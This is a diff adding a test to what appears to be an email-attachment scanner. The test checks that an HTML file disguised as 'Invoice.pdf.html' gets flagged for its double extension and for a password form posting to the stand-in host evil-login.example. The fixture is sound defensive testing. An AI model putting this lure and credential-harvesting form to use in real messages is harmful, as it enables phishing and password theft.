@@ -51,3 +51,14 @@ test('a document\'s text is kept to 2,000 characters per file in the memo, and W
     const out = await A.readAttachments([{ name: 'r.docx', type: '', content: big }]);
     assert.equal(out.attachmentText.length, 2000);
 });
+
+test('0.6.104: past the twelfth file, names are still checked, and attachments are read before inline pictures', async () => {
+    const pixel = Buffer.from('89504e470d0a1a0a0000000d4948445200000001000000010806000000', 'hex');
+    const pics = Array.from({ length: 12 }, (_, i) => ({ name: `p${i}.png`, type: 'image/png', inline: true, content: pixel }));
+    const page = { name: 'Invoice.pdf.html', type: 'text/html', content: Buffer.from('<html><form action="https://evil-login.example/p"><input type="password"></form></html>') };
+    const out = await A.readAttachments([...pics, page]);
+    const kinds = out.signals.map(s => s.kind);
+    assert.ok(kinds.includes('double-extension'), kinds.join());
+    assert.ok(kinds.includes('attachment-login-form'), 'the attachment is read first');
+    assert.ok(out.links.some(l => /evil-login/.test(l.href)));
+});
